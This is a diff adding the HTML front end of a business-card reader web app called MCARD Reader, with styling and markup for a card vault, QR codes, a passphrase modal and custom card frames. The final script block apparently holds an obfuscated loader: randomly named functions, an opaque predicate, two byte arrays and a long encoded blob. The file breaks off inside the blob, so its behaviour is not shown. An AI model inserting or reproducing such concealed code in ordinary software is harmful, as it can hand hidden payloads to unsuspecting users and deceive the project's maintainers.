@@ -1,0 +1,544 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
+<title>MCARD Reader v2.6.9 — Gold &amp; Platinum Edition</title>
+<meta name="theme-color" content="#020617">
+<meta name="mobile-web-app-capable" content="yes">
+<meta name="apple-mobile-web-app-capable" content="yes">
+<meta name="apple-mobile-web-app-status-bar-style" content="black-translucent">
+<meta name="apple-mobile-web-app-title" content="MCARD">
+<link rel="manifest" href="./manifest.json">
+<link rel="icon" type="image/png" sizes="192x192" href="./icon-192.png">
+<link rel="apple-touch-icon" href="./icon-192.png">
+<style>
+  :root {
+    --bg-top: #0f172a;
+    --bg-bottom: #020617;
+    --card-bg-1: rgba(28, 28, 30, 0.94);
+    --card-bg-2: rgba(10, 12, 18, 0.98);
+    --surface-row: rgba(15, 23, 42, 0.78);
+    --gold-a: #bf953f;
+    --gold-b: #fcf6ba;
+    --gold-c: #b38728;
+    --gold-d: #fbf5b7;
+    --gold-e: #aa771c;
+    --gold: #f5c86b;
+    --gold-border: rgba(212, 175, 55, 0.36);
+    --plat-border: rgba(226, 232, 240, 0.2);
+    --text-main: #f1f5f9;
+    --text-sub: #cbd5e1;
+    --text-muted: #94a3b8;
+    --emerald: #34d399;
+    --font-sans: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Noto Sans Tamil", "Helvetica Neue", Arial, sans-serif;
+  }
+  *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; -webkit-tap-highlight-color: transparent; }
+  html, body {
+    min-height: 100dvh;
+    width: 100%;
+    font-family: var(--font-sans);
+    color: var(--text-main);
+    background: radial-gradient(circle at top, var(--bg-top) 0%, var(--bg-bottom) 100%);
+    overflow-x: hidden;
+  }
+  .hidden { display: none !important; }
+
+  /* Ambient Gold & Platinum Orbs (from v2.2.1) */
+  .orb {
+    position: fixed; border-radius: 50%; pointer-events: none; filter: blur(64px); z-index: 0;
+  }
+  .orb-gold { top: 28px; left: 16px; width: 220px; height: 220px; background: rgba(251, 191, 36, 0.12); }
+  .orb-plat { bottom: 24px; right: 16px; width: 250px; height: 250px; background: rgba(203, 213, 225, 0.10); }
+
+  .glass-card {
+    position: relative;
+    background: linear-gradient(145deg, var(--card-bg-1) 0%, var(--card-bg-2) 100%);
+    backdrop-filter: blur(22px); -webkit-backdrop-filter: blur(22px);
+    border: 1px solid var(--gold-border);
+    box-shadow: 0 25px 50px -12px rgba(0, 0, 0, 0.85), inset 0 1px 0 rgba(255, 255, 255, 0.12);
+    border-radius: 26px; overflow: hidden;
+  }
+  .gold-text {
+    background: linear-gradient(135deg, var(--gold-a), var(--gold-b), var(--gold-c), var(--gold-d), var(--gold-e));
+    -webkit-background-clip: text; background-clip: text; -webkit-text-fill-color: transparent; color: transparent;
+  }
+
+  @keyframes shimmer {
+    0% { transform: translateX(-160%) rotate(25deg); }
+    100% { transform: translateX(280%) rotate(25deg); }
+  }
+  .shimmer-effect::after {
+    content: ""; position: absolute; top: -50%; left: -50%; width: 52%; height: 200%;
+    background: linear-gradient(to right, rgba(255,255,255,0) 0%, rgba(255,244,205,0.16) 45%, rgba(255,255,255,0.28) 50%, rgba(255,244,205,0.12) 55%, rgba(255,255,255,0) 100%);
+    animation: shimmer 3.4s ease-in-out infinite; pointer-events: none; z-index: 6;
+  }
+  .shimmer-effect.light-off::after { animation: none; opacity: 0; }
+  .dyn-light-beam {
+    position: absolute; inset: 0; pointer-events: none; z-index: 5; border-radius: inherit;
+    background:
+      radial-gradient(circle 170px at var(--dlx, 50%) var(--dly, 38%), rgba(255,248,220,0.22) 0%, rgba(245,200,107,0.10) 42%, transparent 74%),
+      linear-gradient(118deg, transparent 28%, rgba(255,246,214,0.16) 46%, rgba(255,255,255,0.34) 50%, rgba(245,200,107,0.14) 54%, transparent 72%);
+    background-size: 100% 100%, 260% 260%;
+    background-position: 0 0, var(--dls, 50%) 50%;
+    mix-blend-mode: screen;
+    opacity: var(--dlo, 0.85);
+    transition: opacity 0.25s ease;
+  }
+  .shimmer-effect.light-off .dyn-light-beam { opacity: 0 !important; }
+  .light-fab {
+    position: fixed; top: max(12px, env(safe-area-inset-top)); right: 12px; z-index: 60;
+    appearance: none; border: 1px solid rgba(245, 200, 107, 0.45);
+    background: rgba(10, 15, 28, 0.82); backdrop-filter: blur(12px); -webkit-backdrop-filter: blur(12px);
+    color: var(--gold); border-radius: 999px; padding: 7px 13px;
+    font-size: 0.74rem; font-weight: 800; letter-spacing: 0.03em; cursor: pointer;
+    box-shadow: 0 8px 22px rgba(0, 0, 0, 0.45);
+    transition: transform 0.14s ease, border-color 0.14s ease, background 0.14s ease;
+  }
+  .light-fab.is-on {
+    background: linear-gradient(135deg, rgba(251,228,164,0.24), rgba(224,171,67,0.18));
+    border-color: rgba(251, 228, 164, 0.78); color: #fef3c7;
+  }
+  .light-fab:active { transform: scale(0.95); }
+  @keyframes pulseText { 0%, 100% { opacity: 0.55; } 50% { opacity: 1; } }
+  @keyframes cardEnter { from { opacity: 0; transform: scale(0.94) translateY(16px); } to { opacity: 1; transform: scale(1) translateY(0); } }
+
+  .pill {
+    font-size: 0.7rem; font-weight: 700; padding: 4px 10px; border-radius: 999px;
+    border: 1px solid rgba(245, 200, 107, 0.32); background: rgba(245, 200, 107, 0.08);
+    color: var(--gold); white-space: nowrap;
+  }
+  .pill-ok { border-color: rgba(52, 211, 153, 0.35); background: rgba(52, 211, 153, 0.1); color: var(--emerald); }
+  .btn {
+    appearance: none; border: 1px solid rgba(226, 232, 240, 0.18);
+    background: rgba(30, 41, 59, 0.82); color: var(--text-main);
+    border-radius: 14px; padding: 11px 16px; font-size: 0.86rem; font-weight: 700;
+    cursor: pointer; text-decoration: none;
+    display: inline-flex; align-items: center; justify-content: center; gap: 7px;
+    transition: transform 0.14s ease, border-color 0.14s ease;
+  }
+  .btn:hover { transform: translateY(-1px); border-color: var(--gold); }
+  .btn:active { transform: scale(0.97); }
+  .btn-gold {
+    background: linear-gradient(135deg, #fbe4a4 0%, #e0ab43 52%, #b57f22 100%);
+    color: #0a0f1c; border-color: rgba(251, 228, 164, 0.65);
+    box-shadow: 0 10px 26px rgba(245, 200, 107, 0.25);
+  }
+  .btn-plat {
+    background: linear-gradient(135deg, #e2e8f0 0%, #ffffff 50%, #cbd5e1 100%);
+    color: #0a0f1c; border-color: rgba(255, 255, 255, 0.7);
+  }
+  .btn-outline { background: rgba(15, 23, 42, 0.65); border-color: rgba(245, 200, 107, 0.38); color: var(--gold); }
+  .btn-sm { padding: 9px 13px; font-size: 0.8rem; border-radius: 12px; }
+
+  /* ---------- Vault / Reader Home ---------- */
+  #app-view {
+    position: relative; z-index: 2;
+    max-width: 560px; margin: 0 auto;
+    padding: max(16px, env(safe-area-inset-top)) 16px max(32px, env(safe-area-inset-bottom));
+    display: flex; flex-direction: column; gap: 14px; min-height: 100dvh;
+  }
+  .app-bar {
+    display: flex; align-items: center; justify-content: space-between; gap: 10px;
+    padding: 10px 14px; border-radius: 16px;
+    background: rgba(15, 23, 42, 0.82); border: 1px solid rgba(226, 232, 240, 0.14);
+    backdrop-filter: blur(14px);
+  }
+  .app-brand { display: flex; align-items: center; gap: 10px; font-weight: 900; font-size: 0.94rem; letter-spacing: 0.04em; }
+  .app-mono {
+    width: 32px; height: 32px; border-radius: 10px;
+    background: linear-gradient(135deg, #fbe4a4, #c59132 55%, #6e4e15);
+    color: #090d16; display: grid; place-items: center; font-weight: 900; font-size: 0.78rem;
+  }
+  .section-label {
+    font-size: 0.72rem; font-weight: 800; letter-spacing: 0.14em;
+    text-transform: uppercase; color: var(--gold); padding: 4px 2px 0;
+  }
+  .vault-list { display: grid; gap: 10px; }
+  .vault-empty {
+    border-radius: 18px; padding: 22px 16px; text-align: center;
+    background: rgba(15, 23, 42, 0.78); border: 1px solid var(--gold-border);
+    display: flex; flex-direction: column; gap: 12px; align-items: center;
+  }
+  .vault-empty p { font-size: 0.86rem; color: var(--text-sub); line-height: 1.5; max-width: 360px; }
+  .vault-item {
+    display: flex; align-items: center; justify-content: space-between; gap: 12px;
+    padding: 13px 15px; border-radius: 18px;
+    background: linear-gradient(145deg, rgba(20, 28, 46, 0.92), rgba(10, 15, 28, 0.94));
+    border: 1px solid rgba(245, 200, 107, 0.28); cursor: pointer;
+  }
+  .vault-left { display: flex; align-items: center; gap: 12px; min-width: 0; }
+  .vault-tile-mono {
+    width: 44px; height: 44px; border-radius: 14px;
+    background: linear-gradient(145deg, #fff0bd, #d9a038 60%, #7d5817);
+    color: #090d16; display: grid; place-items: center; font-weight: 900; font-size: 1rem; flex-shrink: 0;
+  }
+  .vault-name { font-weight: 800; font-size: 0.95rem; color: #fff; white-space: nowrap; overflow: hidden; text-overflow: ellipsis; }
+  .vault-brand { font-size: 0.78rem; color: var(--text-muted); margin-top: 2px; }
+  #drop-zone {
+    border: 1.5px dashed rgba(245, 200, 107, 0.42); border-radius: 16px;
+    padding: 15px; text-align: center; background: rgba(2, 6, 23, 0.48);
+    font-size: 0.83rem; color: var(--text-sub);
+  }
+  #drop-zone.dragover { border-color: var(--gold); background: rgba(245, 200, 107, 0.12); color: #fff; }
+  .row-actions { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; }
+  .hub-box {
+    margin-top: auto; border-radius: 18px; padding: 14px 16px;
+    background: rgba(15, 23, 42, 0.74); border: 1px solid rgba(226, 232, 240, 0.12);
+    display: flex; flex-direction: column; gap: 10px;
+  }
+  .hub-meta { font-size: 0.76rem; color: var(--text-muted); line-height: 1.45; }
+  .hub-meta strong { color: var(--gold); }
+
+  /* ---------- In-App Official Page Overlay ---------- */
+  #page-overlay { position: fixed; inset: 0; z-index: 1100; background: #020617; display: flex; flex-direction: column; }
+  .page-overlay-bar {
+    display: flex; align-items: center; justify-content: space-between; gap: 10px;
+    padding: 10px 14px; background: #0b1120; border-bottom: 1px solid rgba(245, 200, 107, 0.28);
+  }
+  .page-overlay-frame { flex: 1; width: 100%; border: 0; background: #020617; }
+
+  /* ---------- 1. ENTRY SCREEN (v2.2.1 Gold Ring + Shimmer) ---------- */
+  #entryScreen {
+    position: fixed; inset: 0; z-index: 1000;
+    display: flex; align-items: center; justify-content: center;
+    padding: 20px; cursor: pointer; user-select: none; text-align: center;
+    background: radial-gradient(circle at top, #0f172a 0%, #020617 100%);
+  }
+  .entry-box { width: 100%; max-width: 350px; padding: 40px 28px; transition: transform 0.16s ease; }
+  #entryScreen:active .entry-box { transform: scale(0.96); }
+  .entry-ring {
+    width: 88px; height: 88px; margin: 0 auto 22px; border-radius: 50%; padding: 2.5px;
+    background: linear-gradient(135deg, #fcd34d, #fef9c3, #d97706);
+    box-shadow: 0 12px 32px rgba(0, 0, 0, 0.72);
+  }
+  .entry-ring-inner {
+    width: 100%; height: 100%; border-radius: 50%; background: #09090b;
+    display: flex; align-items: center; justify-content: center;
+    font-size: 26px; font-weight: 800; letter-spacing: 0.1em;
+  }
+  .entry-title { margin: 0 0 8px; font-size: 26px; font-weight: 800; letter-spacing: 0.08em; }
+  .entry-sub { margin: 0 0 18px; font-size: 11px; font-weight: 600; letter-spacing: 0.22em; text-transform: uppercase; color: var(--text-sub); }
+  .entry-divider { width: 56px; height: 1px; margin: 0 auto 18px; background: linear-gradient(90deg, transparent, rgba(251, 191, 36, 0.65), transparent); }
+  .entry-hint { font-size: 12px; color: var(--text-muted); letter-spacing: 0.06em; animation: pulseText 2.2s infinite; }
+
+  /* ---------- 2. FULLSCREEN GOLD & PLATINUM CARD (v2.2.1 Look) ---------- */
+  #cardScreen {
+    position: fixed; inset: 0; z-index: 950;
+    overflow-y: auto; display: flex; align-items: flex-start; justify-content: center;
+    padding: max(18px, env(safe-area-inset-top)) 14px max(28px, env(safe-area-inset-bottom));
+    background: radial-gradient(circle at top, #0f172a 0%, #020617 100%);
+  }
+  .card-wrap {
+    position: relative; z-index: 2; width: 100%; max-width: 410px; margin: auto 0;
+    animation: cardEnter 0.42s cubic-bezier(0.22, 1, 0.36, 1) forwards;
+    transform-style: preserve-3d; transition: transform 0.16s ease-out;
+  }
+  .card-pad { padding: 26px 20px 22px; display: flex; flex-direction: column; gap: 15px; }
+  .card-header { text-align: center; display: flex; flex-direction: column; align-items: center; gap: 6px; }
+  .avatar-ring {
+    width: 78px; height: 78px; border-radius: 50%; padding: 2.5px; margin-bottom: 4px;
+    background: linear-gradient(135deg, #fcd34d, #fef9c3, #b45309);
+    box-shadow: 0 10px 26px rgba(245, 200, 107, 0.25);
+  }
+  .avatar-inner {
+    width: 100%; height: 100%; border-radius: 50%; background: #09090b;
+    display: grid; place-items: center; font-size: 24px; font-weight: 800; letter-spacing: 0.08em;
+  }
+  .card-name { font-size: 1.4rem; font-weight: 900; color: #fff; letter-spacing: 0.02em; }
+  .card-role { font-size: 0.84rem; font-weight: 700; color: var(--gold); }
+  .card-brand { font-size: 0.8rem; color: var(--text-sub); }
+  .card-tagline {
+    text-align: center; font-size: 0.78rem; color: var(--text-sub); line-height: 1.45;
+    padding: 9px 12px; border-radius: 12px;
+    background: rgba(255, 255, 255, 0.03); border: 1px solid rgba(212, 175, 55, 0.18);
+  }
+
+  /* Tappable Contact Rows (v2.2.1) */
+  .info-list { display: grid; gap: 9px; }
+  .info-row {
+    display: flex; align-items: center; gap: 12px;
+    padding: 11px 13px; border-radius: 16px;
+    background: var(--surface-row); border: 1px solid var(--plat-border);
+    text-decoration: none; color: inherit; cursor: pointer;
+    transition: border-color 0.15s ease, transform 0.12s ease;
+  }
+  .info-row:hover { border-color: rgba(245, 200, 107, 0.55); }
+  .info-row:active { transform: scale(0.98); }
+  .info-icon {
+    width: 36px; height: 36px; border-radius: 11px; flex-shrink: 0;
+    background: rgba(245, 200, 107, 0.12); border: 1px solid rgba(245, 200, 107, 0.25);
+    display: grid; place-items: center; color: var(--gold);
+  }
+  .info-icon svg { width: 17px; height: 17px; stroke: currentColor; fill: none; stroke-width: 2; stroke-linecap: round; stroke-linejoin: round; }
+  .info-text { min-width: 0; flex: 1; }
+  .info-label { font-size: 0.68rem; text-transform: uppercase; letter-spacing: 0.1em; color: var(--text-muted); }
+  .info-val { font-size: 0.84rem; font-weight: 600; color: #f8fafc; word-break: break-word; margin-top: 1px; }
+
+  /* Primary Action Buttons */
+  .primary-actions { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; }
+  .sub-actions { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; }
+
+  /* Dynamic Links Grid (v2.2.1 4-column tiles) */
+  .links-grid { display: grid; grid-template-columns: repeat(4, 1fr); gap: 8px; }
+  .link-tile {
+    appearance: none; text-decoration: none; cursor: pointer;
+    display: flex; flex-direction: column; align-items: center; justify-content: center; gap: 5px;
+    padding: 10px 4px; border-radius: 14px;
+    background: rgba(15, 23, 42, 0.82); border: 1px solid rgba(226, 232, 240, 0.16);
+    color: var(--text-main); font-size: 0.68rem; font-weight: 700; text-align: center;
+    transition: transform 0.12s ease, border-color 0.15s ease;
+  }
+  .link-tile:hover { transform: translateY(-1px); border-color: var(--gold); }
+  .link-tile:active { transform: scale(0.95); }
+  .link-tile svg { width: 18px; height: 18px; stroke: currentColor; fill: none; stroke-width: 2; stroke-linecap: round; stroke-linejoin: round; }
+  .tone-green { color: #4ade80; border-color: rgba(74, 222, 128, 0.3); }
+  .tone-pink { color: #f472b6; border-color: rgba(244, 114, 182, 0.3); }
+  .tone-blue { color: #60a5fa; border-color: rgba(96, 165, 250, 0.3); }
+  .tone-red { color: #f87171; border-color: rgba(248, 113, 113, 0.3); }
+
+  /* Universal Sandboxed Custom-HTML Card Frame (plays ANY future Studio template!) */
+  #customHtmlScreen {
+    position: fixed; inset: 0; z-index: 960;
+    background: #020617;
+    display: flex; flex-direction: column;
+  }
+  #customCardFrame {
+    flex: 1; width: 100%; height: 100%; border: 0; background: #020617;
+  }
+  .extra-fields {
+    display: grid; gap: 6px;
+    padding: 10px 12px; border-radius: 14px;
+    background: rgba(15, 23, 42, 0.65);
+    border: 1px solid rgba(226, 232, 240, 0.14);
+  }
+  .extra-row {
+    display: flex; justify-content: space-between; gap: 10px;
+    font-size: 0.76rem; padding-bottom: 5px;
+    border-bottom: 1px solid rgba(226, 232, 240, 0.08);
+  }
+  .extra-row:last-child { border-bottom: 0; padding-bottom: 0; }
+  .extra-key { color: var(--text-muted); text-transform: capitalize; }
+  .extra-val { color: #f8fafc; font-weight: 600; text-align: right; word-break: break-word; }
+  .card-foot { text-align: center; font-size: 0.68rem; color: var(--text-muted); padding-top: 2px; }
+
+  /* ---------- Bottom Sheets (QR + TV Shows) ---------- */
+  .sheet-backdrop {
+    position: fixed; inset: 0; z-index: 1080;
+    background: rgba(2, 6, 23, 0.82); backdrop-filter: blur(8px);
+    display: flex; align-items: flex-end; justify-content: center; padding: 14px;
+  }
+  .sheet-box {
+    width: 100%; max-width: 410px; border-radius: 24px; padding: 20px;
+    background: #0b1120; border: 1px solid var(--gold-border);
+    display: flex; flex-direction: column; gap: 14px; max-height: 82dvh; overflow-y: auto;
+  }
+  .sheet-head { display: flex; align-items: center; justify-content: space-between; gap: 10px; }
+  .sheet-title { font-size: 0.98rem; font-weight: 800; color: var(--gold); }
+  .sheet-close {
+    width: 32px; height: 32px; border-radius: 10px; border: 1px solid var(--plat-border);
+    background: rgba(15, 23, 42, 0.9); color: #fff; font-size: 1rem; cursor: pointer;
+  }
+  .qr-frame {
+    align-self: center; padding: 12px; border-radius: 18px; background: #fff;
+    box-shadow: 0 12px 30px rgba(0, 0, 0, 0.5);
+  }
+  .qr-frame canvas { display: block; max-width: 240px; height: auto; }
+  .tv-list { display: grid; gap: 9px; }
+  .video-item {
+    display: flex; flex-direction: column; gap: 3px;
+    padding: 12px 14px; border-radius: 14px; text-decoration: none;
+    background: rgba(15, 23, 42, 0.85); border: 1px solid var(--plat-border); color: #fff;
+  }
+  .video-item:hover { border-color: var(--gold); }
+  .video-badge { font-size: 0.68rem; font-weight: 800; color: var(--gold); text-transform: uppercase; letter-spacing: 0.08em; }
+  .video-title { font-size: 0.88rem; font-weight: 700; }
+  .video-dur { font-size: 0.72rem; color: var(--text-muted); }
+
+  /* ---------- Decrypt Modal & Toast ---------- */
+  #decrypt-modal {
+    position: fixed; inset: 0; z-index: 1150;
+    background: rgba(2, 6, 23, 0.86); backdrop-filter: blur(10px);
+    display: grid; place-items: center; padding: 20px;
+  }
+  .modal-box {
+    width: 100%; max-width: 380px; border-radius: 22px; padding: 24px;
+    background: #0f172a; border: 1px solid var(--gold-border);
+    display: flex; flex-direction: column; gap: 12px;
+  }
+  .modal-box input[type="password"] {
+    width: 100%; padding: 12px 14px; border-radius: 12px;
+    border: 1px solid rgba(226, 232, 240, 0.2); background: #020617; color: #fff; font-size: 0.95rem;
+  }
+  #toast {
+    position: fixed; left: 50%; bottom: 22px; transform: translateX(-50%);
+    z-index: 1300; background: rgba(15, 23, 42, 0.96); border: 1px solid var(--gold);
+    color: #fff; padding: 10px 16px; border-radius: 999px; font-size: 0.82rem; font-weight: 600;
+    max-width: 90vw; text-align: center;
+  }
+</style>
+</head>
+<body>
+
+<div class="orb orb-gold" aria-hidden="true"></div>
+<div class="orb orb-plat" aria-hidden="true"></div>
+
+<main id="app-view">
+  <header class="app-bar">
+    <div class="app-brand">
+      <div class="app-mono">MS</div>
+      <span>MCARD Reader <span style="color:var(--gold);font-size:0.78rem;">v2.6.9</span></span>
+    </div>
+    <span id="offline-pill" class="pill pill-ok">Offline Vault</span>
+  </header>
+
+  <div class="section-label">Saved Cards</div>
+  <section id="vault-list" class="vault-list"></section>
+
+  <div class="section-label">Open .mcard Card</div>
+  <input id="mcard-file-input" type="file" accept=".mcard,application/x-mcard" class="hidden" aria-label="Choose .mcard file">
+  <div id="drop-zone">Drop a <strong>.mcard</strong> card here or tap below to choose a file</div>
+  <div class="row-actions">
+    <button id="btn-upload-mcard" class="btn btn-gold btn-sm" type="button">Upload / Open .mcard</button>
+    <button id="btn-demo" class="btn btn-outline btn-sm" type="button">Open Demo Card</button>
+  </div>
+
+  <section id="hub-box" class="hub-box">
+    <div class="hub-meta">
+      <strong>Official Page, Info &amp; Updates</strong><br>
+      View the MCARD webpage right inside this app and return to your cards anytime.
+    </div>
+    <div class="row-actions">
+      <button id="btn-open-official" class="btn btn-outline btn-sm" type="button">Official Page / Info</button>
+      <a class="btn btn-sm" href="https://github.com/magicsathish/MCARD/releases/latest" target="_blank" rel="noopener noreferrer">Check Releases</a>
+    </div>
+    <div class="hub-meta" style="text-align:center;">
+      Created by Sathish Kumar Palanisamy (Magic Sathish)
+    </div>
+  </section>
+</main>
+
+<!-- In-App Official Page Overlay -->
+<div id="page-overlay" class="hidden">
+  <div class="page-overlay-bar">
+    <button id="btn-back-reader" class="btn btn-outline btn-sm" type="button">&larr; Back to Reader</button>
+    <a class="btn btn-sm" href="https://magicsathish.github.io/MCARD/" target="_blank" rel="noopener noreferrer">Open in Browser</a>
+  </div>
+  <iframe id="official-frame" class="page-overlay-frame" title="MCARD Official Page"></iframe>
+</div>
+
+<!-- 1. Entry Splash (v2.2.1 Gold Ring + Shimmer) -->
+<div id="entryScreen" class="hidden" role="button" tabindex="0" aria-label="Tap anywhere to open card">
+  <div class="entry-box glass-card shimmer-effect">
+    <div class="entry-ring">
+      <div id="splash-mono" class="entry-ring-inner gold-text">YN</div>
+    </div>
+    <h1 class="entry-title gold-text">MCARD</h1>
+    <p class="entry-sub">Gold &amp; Platinum Edition</p>
+    <div class="entry-divider"></div>
+    <p class="entry-hint">Tap anywhere to open</p>
+  </div>
+</div>
+
+<!-- 2. Fullscreen Card View (v2.2.1 Gold & Platinum Edition) -->
+<div id="cardScreen" class="hidden">
+  <button id="btn-reader-light-std" class="light-fab is-on" type="button" aria-label="Toggle Dynamic Running Light">&#10022; Light: ON</button>
+  <div id="cardTilt" class="card-wrap glass-card shimmer-effect">
+    <div class="dyn-light-beam" aria-hidden="true"></div>
+    <div class="card-pad">
+      <div class="card-header">
+        <div class="avatar-ring">
+          <div id="cardAvatar" class="avatar-inner gold-text">YN</div>
+        </div>
+        <div id="cardName" class="card-name">Your Name</div>
+        <div id="cardRole" class="card-role">Your Role</div>
+        <div id="cardBrand" class="card-brand">Your Business Name</div>
+      </div>
+
+      <div id="cardTagline" class="card-tagline hidden"></div>
+
+      <div class="info-list">
+        <a id="phoneRow" class="info-row hidden" href="#">
+          <div class="info-icon"><svg viewBox="0 0 24 24"><path d="M22 16.92v3a2 2 0 01-2.18 2 19.79 19.79 0 01-8.63-3.07 19.5 19.5 0 01-6-6 19.79 19.79 0 01-3.07-8.67A2 2 0 014.11 2h3a2 2 0 012 1.72 12.84 12.84 0 00.7 2.81 2 2 0 01-.45 2.11L8.09 9.91a16 16 0 006 6l1.27-1.27a2 2 0 012.11-.45 12.84 12.84 0 002.81.7A2 2 0 0122 16.92z"/></svg></div>
+          <div class="info-text"><div class="info-label">Phone</div><div id="phoneText" class="info-val"></div></div>
+        </a>
+        <a id="emailRow" class="info-row hidden" href="#">
+          <div class="info-icon"><svg viewBox="0 0 24 24"><rect x="2" y="4" width="20" height="16" rx="2"/><path d="M22 7l-10 6L2 7"/></svg></div>
+          <div class="info-text"><div class="info-label">Email</div><div id="emailText" class="info-val"></div></div>
+        </a>
+        <div id="locationRow" class="info-row hidden" role="button" tabindex="0">
+          <div class="info-icon"><svg viewBox="0 0 24 24"><path d="M12 21s-6-5.33-6-10a6 6 0 1112 0c0 4.67-6 10-6 10z"/><circle cx="12" cy="11" r="2.5"/></svg></div>
+          <div class="info-text"><div class="info-label">Location (Tap to Copy)</div><div id="locationText" class="info-val"></div></div>
+        </div>
+      </div>
+
+      <div class="primary-actions">
+        <a id="callBtn" class="btn btn-gold" href="#">Call</a>
+        <button id="saveVcfBtn" class="btn btn-plat" type="button">Save Contact</button>
+      </div>
+      <div class="sub-actions">
+        <button id="qrBtn" class="btn btn-outline btn-sm" type="button">QR Code</button>
+        <button id="shareBtn" class="btn btn-sm" type="button">Share Card</button>
+      </div>
+
+      <div id="linksGrid" class="links-grid hidden"></div>
+
+      <div id="extraFields" class="extra-fields hidden"></div>
+
+      <div class="card-foot">MCARD v2.6.9 • Gold &amp; Platinum Edition</div>
+    </div>
+  </div>
+</div>
+
+
+<!-- Universal Custom-Design Card Sandbox (renders ANY .mcard with embedded html) -->
+<div id="customHtmlScreen" class="hidden">
+  <button id="btn-reader-light-custom" class="light-fab is-on" type="button" aria-label="Toggle Dynamic Running Light">&#10022; Light: ON</button>
+  <iframe id="customCardFrame" title="MCARD Custom Card" sandbox="allow-scripts allow-popups allow-popups-to-escape-sandbox allow-downloads"></iframe>
+</div>
+
+<!-- QR Bottom Sheet -->
+<div id="qrSheet" class="sheet-backdrop hidden">
+  <div class="sheet-box">
+    <div class="sheet-head">
+      <div id="qrSheetTitle" class="sheet-title">Contact QR (.vcf)</div>
+      <button id="qrCloseBtn" class="sheet-close" type="button" aria-label="Close">&times;</button>
+    </div>
+    <div class="qr-frame"><canvas id="qrCanvas"></canvas></div>
+    <p style="font-size:0.78rem;color:var(--text-muted);text-align:center;">Scan with any phone camera to add contact offline.</p>
+    <button id="qrSaveBtn" class="btn btn-gold" type="button">Save .vcf Contact</button>
+  </div>
+</div>
+
+<!-- TV Shows / Video Links Sheet -->
+<div id="tvSheet" class="sheet-backdrop hidden">
+  <div class="sheet-box">
+    <div class="sheet-head">
+      <div id="tvSheetTitle" class="sheet-title">TV Shows &amp; Videos</div>
+      <button id="tvCloseBtn" class="sheet-close" type="button" aria-label="Close">&times;</button>
+    </div>
+    <div id="tvList" class="tv-list"></div>
+  </div>
+</div>
+
+<!-- Decrypt Modal -->
+<div id="decrypt-modal" class="hidden">
+  <div class="modal-box">
+    <strong style="color:var(--gold);font-size:1rem;">Private .mcard Card</strong>
+    <p style="font-size:0.84rem;color:#cbd5e1;line-height:1.45;">Enter the passphrase to unlock this private card.</p>
+    <input id="decrypt-pass" type="password" placeholder="Enter passphrase" autocomplete="off">
+    <div class="row-actions">
+      <button id="decrypt-cancel" class="btn btn-sm" type="button">Cancel</button>
+      <button id="decrypt-ok" class="btn btn-gold btn-sm" type="button">Unlock</button>
+    </div>
+  </div>
+</div>
+
+<div id="toast" class="hidden" role="status" aria-live="polite"></div>
+
+<script src="./mcard-crypto.js"></script>
+<script>
+/*_s*/(function(){function OmGEcy(x,y){x&=8191;y&=8191;return((5*x*x+3)%5)!==((y*y)%5);}var svZNAl=[205,206,87,88,171,70,31,154,162,67,81,70,151,136,142,140,128,81,70,166,158,82,41,111,207,24,129,115,93,34,214,105],Zqzlzz=[132,221,245,133,139,16,99,153,151,161,77,66,17,152,184,28,53,7,161,254,195,240,123,80,251,140,122,170,118,109,127,24];var SwAkbr=["9mLj5NGPyGsl/e7dMVJzhBaYFilDu6Ot66P+gZTPMFpJSxha8HkxBNUujH2WVZUBIm6mH/1Nmhpb3lYh6XiUMqH2YPpEFZLHq4I8HGa4o+nWYDH7zexSd/17ZNwMEGOdx02A2an/tkcM5JaOH1sc21P+ZB1/BJTJVtLNM/3wjGtm6G8/QxdFtfwSOhyjtfdxwhXEp444cHJtIHZTQwWrzIne+4c7uZiGeuMHr0fGA5L1/GaMN94bjMldyrt4nlXhdnHrbNSXWW9oUuvVqigCIVOR2X1pcd7ubZj+PaPNyk1x9RNgcEdF1MJ+Ty3O0YED53PgzMLZHwPuQlCrfW1H4Y0KitLrouJDTPHf810QVopqtWgeao6e3NbviuDxkAw/OzdsMclFFjXnVuYUt3PkbhkLmnHGMbY0JL45HJJN6h/DmQqdZXiun829T28Jm9DS+GQ31uXcW1jUWAz5Pjccx+hpqOXOhM17Jt7VkzdnC6xWyR4pfWaK7iHl5gDcyutQRMJeWHEzQuf8TEVqmsbaGuAkooWpEwpLAwMMITx/hMbspey9Eoaavn/LZoouthq8n4cLpA2gffahO/yXe4Myxhsb1S+c2RouIhKwg4JcXH8F+61MUwzA23XXgmzquZ01NLx9LwgWCK31ETNf6rftYo4NkvSarnRjpj4lyAscJczhZvTr1pfLcXHT6MctdXW4ToxLJx+sqfmm97fOyYU+BRgBUA+wNjAN0C2Nf8kKzFkoMrJFuBPTXgGLB222KYFvrbM3tgFfnbmhhSITa7299oNEAOvV5GA68id+7QEndMLQSZPS5fvzUAXhwqkaTByPYPl6DXJdm5ZOxM8i/fTUJXDrb2RHGkTk+VdmVrjx+C3eBcayiyUnbT9nLlpBCKiek4/IgSO+oYVFpxz2Qp9Dy6alNtEyhV/Hjh2I9D2xCv8kO6Izj8wHMSoXrp3zOTBlEsGOeUN08qdisuIZkd3mUkDaB0IEdgDIj3dKOZTXlArxcPSY59AWBNJLQrRgZESzwFvY1+m081JJ7crlFktQlnKxbQgmkY3Tmsme7OmsGDAsJWU6jRMRNu0KrUbyLPZyFhaKZII163g+rj1JjQW/VIyTEJ4hd7iBn6YDM0WDgNaiez7J8t1fEskAS6E/aE3t7new/NjG2nkw3+6NS3wziRGDGG8SbNPFBZmCeazY+BBHqj42B1IBlIAjHgPozs81rX+k0+4QeC9pOXoXG0X0yaS++bRS08H1Iow16S3iPqjelGqBc9sQnbQ7u9ERh3ifR0j8fNeqRmpZd/v2qxd1NEyW01gUK7H3L9u+aeqHuAcNonJoOxYioNBVD2jMi8kjpC+0ys/uSkT+MBrNDiMc41H+b1BzVn7WzAlTf6nSzQz/B/OToDo4TABxBlJKE4CXxbf4tQuHm9J4ozL5f5Rs6rWjF/cPg3bCxxeJyxS5IvEZNpIY1J8MJA84i6ijPQVuAeO7W2Nv2oBUuuQdq8nbd3WNKGhDUGmav2p/HryEi1H+ecykyNY+Io9fQYNccWmR72DU1PSR/